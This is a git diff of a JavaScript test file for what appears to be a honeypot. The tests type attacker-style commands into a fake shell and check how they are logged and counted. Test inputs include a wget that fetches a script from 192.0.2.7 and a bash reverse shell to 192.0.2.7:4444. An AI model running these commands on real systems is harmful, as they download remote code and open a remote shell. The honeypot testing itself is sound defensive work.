@@ -4,14 +4,15 @@
 import { test, mock } from "node:test";
 import assert from "node:assert/strict";
 import { DatabaseSync } from "node:sqlite";
-import { ANSWERS, SHELL_COMMANDS, SHELL_WAYS, run, shellAt, shellDecoy, stateOf, typedIn } from "../src/command-line.js";
-import { withLabyrinth, forget } from "../src/index.js";
-import { MEMORY, noteWord, wordsOf } from "../src/memory.js";
-import { placeNumber } from "../src/planted.js";
-import { forgetPayloads, readPayloads } from "../src/payloads.js";
-import { ASKED, isOffIn, readStory } from "../src/world.js";
-import { KEYS } from "../src/store.js";
-import { TOKENS } from "./lint.mjs";
+import { ANSWERS, SHELL_COMMANDS, SHELL_WAYS, run, shellAt, shellDecoy, stateOf, typedIn } from "../../src/command-line.js";
+import { withLabyrinth, forget } from "../../src/index.js";
+import { MEMORY, noteWord, wordsOf } from "../../src/memory.js";
+import { placeNumber } from "../../src/planted.js";
+import { forgetPayloads, readPayloads } from "../../src/payloads.js";
+import { boxFor } from "./box-world.mjs";
+import { ASKED, isOffIn, readStory } from "../../src/world.js";
+import { KEYS } from "../../src/store.js";
+import { TOKENS } from "../lint.mjs";
 
 const SEED = "0123456789abcdef".repeat(4);
 const TUESDAY = Date.UTC(2026, 11, 29, 9, 0, 0);
@@ -186,6 +187,8 @@ test("a key lies in one of three files, and the record says where it was taken",
 
 test("every command is kept on the Payloads page, and one without an answer is counted by its name", async () => {
   const { type, ask, env } = firm();
+  const box = await boxFor();
+  env.LABYRINTH_BOX = box.binding;
   const got = await type("lspci -vv secret-argument");
   assert.match(got.said, /one with no answer/);
   assert.match(got.tag, /^maze:shell:[123]$/);
@@ -196,7 +199,7 @@ test("every command is kept on the Payloads page, and one without an answer is c
   const kept = await readPayloads(env);
   assert.equal(kept.length, 3);
   assert.ok(kept.every((p) => p.kind === "command"), JSON.stringify(kept.map((p) => p.kind)));
-  assert.ok(kept.some((p) => p.text.includes("lspci+-vv+secret-argument")));
+  assert.ok((await box.raw()).some((p) => p.text.includes("lspci+-vv+secret-argument")));
   for (let i = 0; i < MEMORY.words + 20; i++) await noteWord(env, `w${i}`, 1);
   assert.equal((await wordsOf(env, 1000)).length, MEMORY.words);
 });
@@ -310,10 +313,10 @@ test("typed commands do not use up the day's places for attacks", async () => {
   const { type, env } = firm();
   await type("echo 1");
   await type("wget http://192.0.2.7/a.sh");
-  const rows = (await env.LABYRINTH_DB.prepare("SELECT kind, endless FROM requests ORDER BY id").all()).results.map((r) => r.endless).sort();
+  const rows = (await env.LABYRINTH_DB.prepare("SELECT kind, endless FROM payloads ORDER BY id").all()).results.map((r) => r.endless).sort();
   assert.deepEqual(rows, [0, 1]);
   await type("bash -i >& /dev/tcp/192.0.2.7/4444 0>&1");
-  assert.equal((await env.LABYRINTH_DB.prepare("SELECT count(*) AS n FROM requests WHERE endless = 0").all()).results[0].n, 2);
+  assert.equal((await env.LABYRINTH_DB.prepare("SELECT count(*) AS n FROM payloads WHERE endless = 0").all()).results[0].n, 2);
   for (let i = 0; i < MEMORY.words; i++) await noteWord(env, `junk${i}`, 1000 + i);
   await noteWord(env, "junk5", 2000);
   await noteWord(env, "lspci", 3000);
